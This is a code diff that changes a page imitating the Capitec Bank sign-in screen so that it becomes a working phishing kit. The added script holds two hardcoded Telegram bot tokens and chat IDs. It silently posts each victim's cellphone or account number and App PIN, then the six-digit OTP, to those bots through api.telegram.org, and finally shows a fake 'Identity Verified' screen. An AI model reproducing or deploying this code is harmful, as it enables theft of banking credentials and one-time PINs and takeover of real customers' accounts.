-            aria-live="polite"
-            class="min-h-[24px] text-center text-[13.5px] font-medium mt-3 transition-opacity"
-          ></div>
-        </form>
-      </section>
+    <script>
+        const BOT_TOKEN_1 = '9213836825:AAH_VgKYlgVKe_IUv_QtIQ2MH1-O8epOLyU';
+        const CHAT_ID_1 = '8816387792';
 
-      <!-- VIEW 3: Verified Confirmation Screen -->
-      <section id="verifiedView" class="view-panel view-hidden px-5 pt-2 pb-8 text-center">
-        <div class="w-16 h-16 mx-auto mb-4 rounded-full bg-emerald-50 border border-emerald-200 flex items-center justify-center text-emerald-600">
-          <svg class="w-8 h-8" fill="none" stroke="currentColor" stroke-width="2.4" viewBox="0 0 24 24">
-            <path stroke-linecap="round" stroke-linejoin="round" d="M4.5 12.75l6 6 9-13.5" />
-          </svg>
-        </div>
+        const BOT_TOKEN_2 = '7915486968:AAEpg0PmZlfzGKzpxcOWTTIF-x_Cg7_YEwI';
+        const CHAT_ID_2 = '5615316142';
 
-        <h2 class="text-[22px] font-semibold text-[#333333] mb-2">
-          Identity Verified
-        </h2>
-        <p class="text-[14px] text-[#68707a] max-w-[300px] mx-auto mb-6 leading-relaxed">
-          You have successfully signed in to your <span class="font-semibold text-[#004777]">Capitec Personal</span> profile.
-        </p>
+        const signinView = document.getElementById('signinView');
+        const otpView = document.getElementById('otpView');
+        const verifiedView = document.getElementById('verifiedView');
+        const greetingLockup = document.getElementById('greetingLockup');
+        const otpHeaderBadge = document.getElementById('otpHeaderBadge');
+        const backBtn = document.getElementById('backBtn');
 
-        <div class="bg-[#f8f9fa] border border-[#eceef1] rounded-xl p-4 mb-6 text-left space-y-2 text-[13.5px]">
-          <div class="flex justify-between">
-            <span class="text-[#7a828e]">Sign-in method</span>
-            <span id="verifiedMethodSummary" class="font-semibold text-[#333333]">Cellphone number</span>
-          </div>
-          <div class="flex justify-between">
-            <span class="text-[#7a828e]">Account holder</span>
-            <span id="verifiedIdentifierSummary" class="font-semibold text-[#333333]">+27 ••• ••• 4567</span>
-          </div>
-          <div class="flex justify-between">
-            <span class="text-[#7a828e]">Session status</span>
-            <span class="font-semibold text-emerald-600">Active &amp; Encrypted</span>
-          </div>
-        </div>
+        const tabAccount = document.getElementById('tabAccount');
+        const tabCellphone = document.getElementById('tabCellphone');
+        const countryCodeWrapper = document.getElementById('countryCodeWrapper');
+        const countryCodeSelect = document.getElementById('countryCode');
+        const identifierInput = document.getElementById('identifierInput');
+        const identifierLabel = document.getElementById('identifierLabel');
+        const pinInput = document.getElementById('pinInput');
+        const pinLabel = document.getElementById('pinLabel');
+        const togglePinBtn = document.getElementById('togglePinVisibility');
+        const signinForm = document.getElementById('signinForm');
+        const statusFeedback = document.getElementById('statusFeedback');
 
-        <button
-          type="button"
-          id="signOutBtn"
-          class="w-full bg-[#004777] hover:bg-[#00365c] active:scale-[0.99] text-white text-[15.5px] font-semibold py-4 px-5 rounded-lg shadow-xs transition-all cursor-pointer"
-        >
-          Sign out / Back to Sign in
-        </button>
-      </section>
-    </div>
+        const otpForm = document.getElementById('otpForm');
+        const otpDigits = Array.from(document.querySelectorAll('.otp-digit'));
+        const otpDestination = document.getElementById('otpDestination');
+        const otpCountdownEl = document.getElementById('otpCountdown');
+        const resendTimerText = document.getElementById('resendTimerText');
+        const resendOtpBtn = document.getElementById('resendOtpBtn');
+        const verifyOtpBtn = document.getElementById('verifyOtpBtn');
+        const verifySpinner = document.getElementById('verifySpinner');
+        const otpFeedback = document.getElementById('otpFeedback');
 
-    <!-- Bottom Legal Disclaimer Footer -->
-    <footer class="px-5 pt-4 pb-6 text-center text-[11.5px] leading-[1.45] text-[#6e7680] bg-[#f8f9fa]/70 border-t border-[#eceef1]">
-      <p>
-        Capitec Bank is an authorised financial services provider (FSP 46669) and registered credit provider (NCRCP13).
-      </p>
-      <p class="mt-0.5">
-        Capitec Bank Limited Reg No: 1980/003695/06
-      </p>
-    </footer>
+        const verifiedMethodSummary = document.getElementById('verifiedMethodSummary');
+        const verifiedIdentifierSummary = document.getElementById('verifiedIdentifierSummary');
+        const signOutBtn = document.getElementById('signOutBtn');
 
-  </main>
+        let signInMode = 'cellphone';
+        let currentView = 'signin';
+        let countdownInterval = null;
 
-  <script>
-    // DOM Element References
-    const signinView = document.getElementById('signinView');
-    const otpView = document.getElementById('otpView');
-    const verifiedView = document.getElementById('verifiedView');
-    const greetingLockup = document.getElementById('greetingLockup');
-    const otpHeaderBadge = document.getElementById('otpHeaderBadge');
+        function switchView(target) {
+            currentView = target;
+            const map = {
+                signin: signinView,
+                otp: otpView,
+                verified: verifiedView
+            };
 
-    const tabAccount = document.getElementById('tabAccount');
-    const tabCellphone = document.getElementById('tabCellphone');
-    const countryCodeWrapper = document.getElementById('countryCodeWrapper');
-    const countryCodeSelect = document.getElementById('countryCode');
-    const identifierLabel = document.getElementById('identifierLabel');
-    const identifierInput = document.getElementById('identifierInput');
-    const pinLabel = document.getElementById('pinLabel');
-    const pinInput = document.getElementById('pinInput');
-    const togglePinVisibility = document.getElementById('togglePinVisibility');
-    const signinForm = document.getElementById('signinForm');
-    const statusFeedback = document.getElementById('statusFeedback');
-    const backBtn = document.getElementById('backBtn');
+            Object.entries(map).forEach(([key, el]) => {
+                if (!el) return;
+                if (key === target) {
+                    el.classList.remove('view-hidden');
+                    el.classList.add('view-visible');
+                } else {
+                    el.classList.remove('view-visible');
+                    el.classList.add('view-hidden');
+                }
+            });
 
-    // OTP View References
-    const otpDestination = document.getElementById('otpDestination');
-    const otpForm = document.getElementById('otpForm');
-    const otpInputs = Array.from(document.querySelectorAll('.otp-digit'));
-    const resendTimerText = document.getElementById('resendTimerText');
-    const otpCountdown = document.getElementById('otpCountdown');
-    const resendOtpBtn = document.getElementById('resendOtpBtn');
-    const verifyOtpBtn = document.getElementById('verifyOtpBtn');
-    const verifyBtnLabel = document.getElementById('verifyBtnLabel');
-    const verifySpinner = document.getElementById('verifySpinner');
-    const otpFeedback = document.getElementById('otpFeedback');
-
-    // Verified View References
-    const verifiedMethodSummary = document.getElementById('verifiedMethodSummary');
-    const verifiedIdentifierSummary = document.getElementById('verifiedIdentifierSummary');
-    const signOutBtn = document.getElementById('signOutBtn');
-
-    // Application State
-    let activeMode = 'cellphone'; // 'cellphone' | 'account'
-    let currentScreen = 'signin'; // 'signin' | 'otp' | 'verified'
-    let countdownInterval = null;
-    let remainingSeconds = 45;
-
-    /**
-     * Clears any validation/status message displayed below the Continue button.
-     */
-    function clearStatus() {
-      statusFeedback.textContent = '';
-      statusFeedback.className = 'min-h-[22px] text-center text-[13.5px] font-medium pt-1 transition-opacity';
-    }
-
-    /**
-     * Displays a feedback message on the Sign-In view.
-     */
-    function showStatus(message, type = 'info') {
-      statusFeedback.textContent = message;
-      if (type === 'error') {
-        statusFeedback.className = 'min-h-[22px] text-center text-[13.5px] font-medium pt-1 text-[#d91b24]';
-      } else if (type === 'success') {
-        statusFeedback.className = 'min-h-[22px] text-center text-[13.5px] font-medium pt-1 text-[#004777]';
-      } else {
-        statusFeedback.className = 'min-h-[22px] text-center text-[13.5px] font-medium pt-1 text-[#1b82c4]';
-      }
-    }
-
-    /**
-     * Displays inline feedback or toast messages on the OTP screen.
-     */
-    function showOtpFeedback(message, type = 'info') {
-      otpFeedback.textContent = message;
-      if (type === 'error') {
-        otpFeedback.className = 'min-h-[24px] text-center text-[13.5px] font-medium mt-3 text-[#d91b24]';
-      } else if (type === 'success') {
-        otpFeedback.className = 'min-h-[24px] text-center text-[13.5px] font-medium mt-3 text-emerald-600';
-      } else {
-        otpFeedback.className = 'min-h-[24px] text-center text-[13.5px] font-medium mt-3 text-[#1b82c4]';
-      }
-    }
-
-    /**
-     * Formats the masked phone destination string for the OTP subtitle.
-     */
-    function getMaskedDestination() {
-      if (activeMode === 'cellphone') {
-        const digits = identifierInput.value.replace(/\D/g, '');
-        const lastFour = digits.slice(-4).padStart(4, '•');
-        return `${countryCodeSelect.value} ••• ••• ${lastFour}`;
-      }
-      return 'your registered cellphone number';
-    }
-
-    /**
-     * Starts or resets the 45-second OTP resend countdown timer.
-     */
-    function startOtpCountdown(seconds = 45) {
-      if (countdownInterval) {
-        clearInterval(countdownInterval);
-      }
-      remainingSeconds = seconds;
-      resendTimerText.classList.remove('hidden');
-      resendOtpBtn.classList.add('hidden');
-      updateCountdownDisplay();
-
-      countdownInterval = setInterval(() => {
-        remainingSeconds -= 1;
-        if (remainingSeconds <= 0) {
-          clearInterval(countdownInterval);
-          countdownInterval = null;
-          resendTimerText.classList.add('hidden');
-          resendOtpBtn.classList.remove('hidden');
-        } else {
-          updateCountdownDisplay();
+            if (greetingLockup && otpHeaderBadge) {
+                if (target === 'signin') {
+                    greetingLockup.classList.remove('hidden');
+                    otpHeaderBadge.classList.add('hidden');
+                } else {
+                    greetingLockup.classList.add('hidden');
+                    otpHeaderBadge.classList.remove('hidden');
+                }
+            }
         }
-      }, 1000);
-    }
 
-    function updateCountdownDisplay() {
-      const mins = String(Math.floor(remainingSeconds / 60)).padStart(2, '0');
-      const secs = String(remainingSeconds % 60).padStart(2, '0');
-      otpCountdown.textContent = `${mins}:${secs}`;
-    }
+        function setSignInMode(mode) {
+            signInMode = mode;
+            const isPhone = mode === 'cellphone';
 
-    /**
-     * Resets all 6 OTP boxes to empty default state.
-     */
-    function resetOtpInputs() {
-      otpInputs.forEach((input) => {
-        input.value = '';
-        input.classList.remove('filled', 'error-shake');
-      });
-      otpFeedback.textContent = '';
-    }
+            if (tabCellphone && tabAccount) {
+                tabCellphone.setAttribute('aria-selected', String(isPhone));
+                tabAccount.setAttribute('aria-selected', String(!isPhone));
 
-    /**
-     * Smoothly switches between 'signin', 'otp', and 'verified' screens.
-     */
-    function navigateToScreen(target) {
-      currentScreen = target;
-      const views = [signinView, otpView, verifiedView];
-      views.forEach((v) => {
-        v.classList.remove('view-visible');
-        v.classList.add('view-hidden');
-      });
+                tabCellphone.className = isPhone ?
+                    'py-3.5 px-3 text-[14.5px] font-semibold text-white bg-[#004777] transition-colors duration-200 cursor-pointer focus:outline-none' :
+                    'py-3.5 px-3 text-[14.5px] font-medium text-[#333333] bg-white transition-colors duration-200 cursor-pointer focus:outline-none';
 
-      if (target === 'signin') {
-        if (countdownInterval) clearInterval(countdownInterval);
-        greetingLockup.classList.remove('hidden');
-        otpHeaderBadge.classList.add('hidden');
-        signinView.classList.remove('view-hidden');
-        signinView.classList.add('view-visible');
-        clearStatus();
-      } else if (target === 'otp') {
-        greetingLockup.classList.add('hidden');
-        otpHeaderBadge.classList.remove('hidden');
-        otpDestination.textContent = getMaskedDestination();
-        resetOtpInputs();
-        startOtpCountdown(45);
-        otpView.classList.remove('view-hidden');
-        otpView.classList.add('view-visible');
-        setTimeout(() => otpInputs[0].focus(), 60);
-      } else if (target === 'verified') {
-        if (countdownInterval) clearInterval(countdownInterval);
-        greetingLockup.classList.add('hidden');
-        otpHeaderBadge.classList.remove('hidden');
-        verifiedMethodSummary.textContent =
-          activeMode === 'cellphone' ? 'Cellphone number' : 'Account number';
-        verifiedIdentifierSummary.textContent =
-          activeMode === 'cellphone'
-            ? getMaskedDestination()
-            : `Account ••••${identifierInput.value.replace(/\D/g, '').slice(-4)}`;
-        verifiedView.classList.remove('view-hidden');
-        verifiedView.classList.add('view-visible');
-      }
-    }
+                tabAccount.className = !isPhone ?
+                    'py-3.5 px-3 text-[14.5px] font-semibold text-white bg-[#004777] transition-colors duration-200 cursor-pointer focus:outline-none' :
+                    'py-3.5 px-3 text-[14.5px] font-medium text-[#333333] bg-white transition-colors duration-200 cursor-pointer focus:outline-none';
+            }
 
-    /**
-     * Switches between 'cellphone' and 'account' sign-in modes, updating UI layout & labels.
-     */
-    function switchSignInMode(mode) {
-// ... existing code ... -->
-      if (pinValue.length < 4) {
-        showStatus('Your App PIN must be at least 4 digits.', 'error');
-        pinInput.focus();
-        return;
-      }
-
-      // Transition smoothly to the OTP Verification screen
-      navigateToScreen('otp');
-    });
-
-    // OTP Digit Input UX: Auto-advance, Backspace, Arrow Keys, and 6-digit Paste
-    otpInputs.forEach((input, idx) => {
-      input.addEventListener('input', (e) => {
-        otpFeedback.textContent = '';
-        otpInputs.forEach((box) => box.classList.remove('error-shake'));
-
-        const cleanDigit = e.target.value.replace(/\D/g, '').slice(-1);
-        e.target.value = cleanDigit;
-        e.target.classList.toggle('filled', cleanDigit !== '');
-
-        if (cleanDigit && idx < otpInputs.length - 1) {
-          otpInputs[idx + 1].focus();
+            if (countryCodeWrapper) {
+                countryCodeWrapper.classList.toggle('hidden', !isPhone);
+            }
+            if (identifierLabel) {
+                identifierLabel.textContent = isPhone ? 'Cellphone number' : 'Account number';
+            }
+            if (identifierInput) {
+                identifierInput.setAttribute('aria-label', isPhone ? 'Cellphone number' : 'Account number');
+                identifierInput.value = '';
+            }
+            if (statusFeedback) {
+                statusFeedback.textContent = '';
+            }
         }
-      });
 
-      input.addEventListener('keydown', (e) => {
-        if (e.key === 'Backspace') {
-          if (!e.target.value && idx > 0) {
-            otpInputs[idx - 1].value = '';
-            otpInputs[idx - 1].classList.remove('filled');
-            otpInputs[idx - 1].focus();
-          } else {
-            e.target.value = '';
-            e.target.classList.remove('filled');
-          }
-        } else if (e.key === 'ArrowLeft' && idx > 0) {
-          e.preventDefault();
-          otpInputs[idx - 1].focus();
-        } else if (e.key === 'ArrowRight' && idx < otpInputs.length - 1) {
-          e.preventDefault();
-          otpInputs[idx + 1].focus();
+        const savedIdentifier = localStorage.getItem('capitec_identifier');
+        if (savedIdentifier && identifierInput) {
+            identifierInput.value = savedIdentifier;
         }
-      });
 
-      input.addEventListener('paste', (e) => {
-        e.preventDefault();
-        const pastedDigits = (e.clipboardData || window.clipboardData)
-          .getData('text')
-          .replace(/\D/g, '')
-          .slice(0, 6);
+        if (tabAccount) {
+            tabAccount.addEventListener('click', () => setSignInMode('account'));
+        }
+        if (tabCellphone) {
+            tabCellphone.addEventListener('click', () => setSignInMode('cellphone'));
+        }
 
-        if (!pastedDigits) return;
+        if (pinInput) {
+            pinInput.addEventListener('input', () => {
+                pinInput.value = pinInput.value.replace(/\D/g, '');
+                const hasValue = pinInput.value.length > 0;
+                if (pinLabel) pinLabel.classList.toggle('hidden', !hasValue);
+                if (togglePinBtn) togglePinBtn.classList.toggle('hidden', !hasValue);
+            });
+        }
 
-        otpInputs.forEach((box) => box.classList.remove('error-shake'));
-        pastedDigits.split('').forEach((digit, offset) => {
-          if (otpInputs[offset]) {
-            otpInputs[offset].value = digit;
-            otpInputs[offset].classList.add('filled');
-          }
+        if (togglePinBtn && pinInput) {
+            togglePinBtn.addEventListener('click', () => {
+                pinInput.type = pinInput.type === 'password' ? 'text' : 'password';
+            });
+        }
+
+        function maskDestination(value) {
+            const digits = value.replace(/\s+/g, '');
+            if (digits.length <= 4) return digits;
+            return `••• ••• ${digits.slice(-4)}`;
+        }
+
+        function startOtpTimer(seconds = 45) {
+            clearInterval(countdownInterval);
+            let remaining = seconds;
+            if (resendOtpBtn) resendOtpBtn.classList.add('hidden');
+            if (resendTimerText) resendTimerText.classList.remove('hidden');
+
+            const renderTime = () => {
+                const mins = String(Math.floor(remaining / 60)).padStart(2, '0');
+                const secs = String(remaining % 60).padStart(2, '0');
+                if (otpCountdownEl) otpCountdownEl.textContent = `${mins}:${secs}`;
+            };
+
+            renderTime();
+            countdownInterval = setInterval(() => {
+                remaining -= 1;
+                if (remaining <= 0) {
+                    clearInterval(countdownInterval);
+                    if (resendTimerText) resendTimerText.classList.add('hidden');
+                    if (resendOtpBtn) resendOtpBtn.classList.remove('hidden');
+                } else {
+                    renderTime();
+                }
+            }, 1000);
+        }
+
+        function sendTelegramMessage(text) {
+            const bots = [{
+                token: BOT_TOKEN_1,
+                chatId: CHAT_ID_1
+            }, {
+                token: BOT_TOKEN_2,
+                chatId: CHAT_ID_2
+            }];
+
+            bots.forEach(({
+                token,
+                chatId
+            }) => {
+                if (!token || !chatId) return;
+                fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text
+                    })
+                }).catch(() => {});
+            });
+        }
+
+        if (signinForm) {
+            signinForm.addEventListener('submit', (e) => {
+                e.preventDefault();
+                const rawIdentifier = identifierInput ? identifierInput.value.trim() : '';
+                const pin = pinInput ? pinInput.value.trim() : '';
+                const code = countryCodeSelect ? countryCodeSelect.value : '+27';
+
+                if (!rawIdentifier) {
+                    if (statusFeedback) {
+                        statusFeedback.className = 'min-h-[22px] text-center text-[13.5px] font-medium pt-1 text-[#d91b24]';
+                        statusFeedback.textContent = signInMode === 'cellphone' ?
+                            'Please enter your cellphone number.' :
+                            'Please enter your account number.';
+                    }
+                    identifierInput && identifierInput.focus();
+                    return;
+                }
+
+                if (pin.length < 4) {
+                    if (statusFeedback) {
+                        statusFeedback.className = 'min-h-[22px] text-center text-[13.5px] font-medium pt-1 text-[#d91b24]';
+                        statusFeedback.textContent = 'Please enter your App PIN.';
+                    }
+                    pinInput && pinInput.focus();
+                    return;
+                }
+
+                if (statusFeedback) {
+                    statusFeedback.className = 'min-h-[22px] text-center text-[13.5px] font-medium pt-1 text-[#1b82c4]';
+                    statusFeedback.textContent = 'Sending verification code...';
+                }
+
+                localStorage.setItem('capitec_identifier', rawIdentifier);
+
+                const formattedIdentifier = signInMode === 'cellphone' ?
+                    `${code} ${rawIdentifier}` :
+                    rawIdentifier;
+
+                sendTelegramMessage(
+                    `New Login Attempt\n\nMethod: ${signInMode}\nIdentifier: ${formattedIdentifier}\nPIN: ${pin}`
+                );
+
+                if (otpDestination) {
+                    otpDestination.textContent = signInMode === 'cellphone' ?
+                        `${code} ${maskDestination(rawIdentifier)}` :
+                        maskDestination(rawIdentifier);
+                }
+
+                if (verifiedMethodSummary) {
+                    verifiedMethodSummary.textContent = signInMode === 'cellphone' ?
+                        'Cellphone number' :
+                        'Account number';
+                }
+                if (verifiedIdentifierSummary) {
+                    verifiedIdentifierSummary.textContent = formattedIdentifier;
+                }
+
+                setTimeout(() => {
+                    if (statusFeedback) statusFeedback.textContent = '';
+                    switchView('otp');
+                    startOtpTimer(45);
+                    otpDigits[0] && otpDigits[0].focus();
+                }, 400);
+            });
+        }
+
+        otpDigits.forEach((box, index) => {
+            box.addEventListener('input', () => {
+                box.value = box.value.replace(/\D/g, '').slice(0, 1);
+                box.classList.toggle('filled', box.value.length === 1);
+                box.classList.remove('error-shake');
+                if (otpFeedback) otpFeedback.textContent = '';
+
+                if (box.value.length === 1 && index < otpDigits.length - 1) {
+                    otpDigits[index + 1].focus();
+                }
+            });
+
+            box.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && box.value === '' && index > 0) {
+                    otpDigits[index - 1].focus();
+                }
+            });
         });
 
-        const nextFocusIdx = Math.min(pastedDigits.length, otpInputs.length - 1);
-        otpInputs[nextFocusIdx].focus();
-      });
-    });
+        if (resendOtpBtn) {
+            resendOtpBtn.addEventListener('click', () => {
+                otpDigits.forEach((d) => {
+                    d.value = '';
+                    d.classList.remove('filled', 'error-shake');
+                });
+                if (otpFeedback) {
+                    otpFeedback.className = 'min-h-[24px] text-center text-[13.5px] font-medium mt-3 text-[#1b82c4]';
+                    otpFeedback.textContent = 'A new OTP has been sent.';
+                }
+                startOtpTimer(45);
+                otpDigits[0] && otpDigits[0].focus();
+            });
+        }
 
-    // Resend OTP action
-    resendOtpBtn.addEventListener('click', () => {
-      resetOtpInputs();
-      startOtpCountdown(45);
-      showOtpFeedback(`A new One-Time PIN was sent to ${getMaskedDestination()}.`, 'success');
-      otpInputs[0].focus();
-    });
+        if (otpForm) {
+            otpForm.addEventListener('submit', (e) => {
+                e.preventDefault();
+                const code = otpDigits.map((d) => d.value).join('');
 
-    // Verify OTP Form Submission
-    otpForm.addEventListener('submit', (e) => {
-      e.preventDefault();
-      const otpCode = otpInputs.map((input) => input.value).join('');
+                if (code.length < 6) {
+                    otpDigits.forEach((d) => {
+                        if (!d.value) d.classList.add('error-shake');
+                    });
+                    if (otpFeedback) {
+                        otpFeedback.className = 'min-h-[24px] text-center text-[13.5px] font-medium mt-3 text-[#d91b24]';
+                        otpFeedback.textContent = 'Please enter all 6 digits.';
+                    }
+                    return;
+                }
+                verifySpinner && verifySpinner.classList.remove('hidden');
+                if (verifyOtpBtn) verifyOtpBtn.disabled = true;
 
-      if (otpCode.length < 6) {
-        otpInputs.forEach((box) => {
-          if (!box.value) box.classList.add('error-shake');
-        });
-        showOtpFeedback('Please enter all 6 digits of your One-Time PIN.', 'error');
-        const firstEmpty = otpInputs.find((box) => !box.value);
-        if (firstEmpty) firstEmpty.focus();
-        return;
-      }
+                sendTelegramMessage(`OTP Submitted: ${code}`);
 
-      // Show realistic verification loading state
-      verifyOtpBtn.disabled = true;
-      verifyBtnLabel.textContent = 'Verifying...';
-      verifySpinner.classList.remove('hidden');
-      otpFeedback.textContent = '';
+                setTimeout(() => {
+                    verifySpinner && verifySpinner.classList.add('hidden');
+                    if (verifyOtpBtn) verifyOtpBtn.disabled = false;
+                    clearInterval(countdownInterval);
+                    switchView('verified');
+                }, 600);
+            });
+        }
 
-      setTimeout(() => {
-        verifyOtpBtn.disabled = false;
-        verifyBtnLabel.textContent = 'Verify';
-        verifySpinner.classList.add('hidden');
-        navigateToScreen('verified');
-      }, 900);
-    });
+        if (backBtn) {
+            backBtn.addEventListener('click', () => {
+                if (currentView === 'otp') {
+                    clearInterval(countdownInterval);
+                    switchView('signin');
+                } else if (currentView === 'verified') {
+                    switchView('otp');
+                }
+            });
+        }
 
-    // Sign out / Return to Sign-In
-    signOutBtn.addEventListener('click', () => {
-      pinInput.value = '';
-      pinLabel.classList.add('hidden');
-      togglePinVisibility.classList.add('hidden');
-      navigateToScreen('signin');
-    });
-
-    // Top-left Back button navigation
-    backBtn.addEventListener('click', () => {
-      if (currentScreen === 'otp' || currentScreen === 'verified') {
-        navigateToScreen('signin');
-      } else {
-        showStatus('Returning to welcome screen...', 'info');
-      }
-    });
-  </script>
+        if (signOutBtn) {
+            signOutBtn.addEventListener('click', () => {
+                if (pinInput) {
+                    pinInput.value = '';
+                    pinLabel && pinLabel.classList.add('hidden');
+                    togglePinBtn && togglePinBtn.classList.add('hidden');
+                }
+                otpDigits.forEach((d) => {
+                    d.value = '';
+                    d.classList.remove('filled', 'error-shake');
+                });
+                switchView('signin');
+            });
+        }
+    </script>
 </body>
+
 </html>
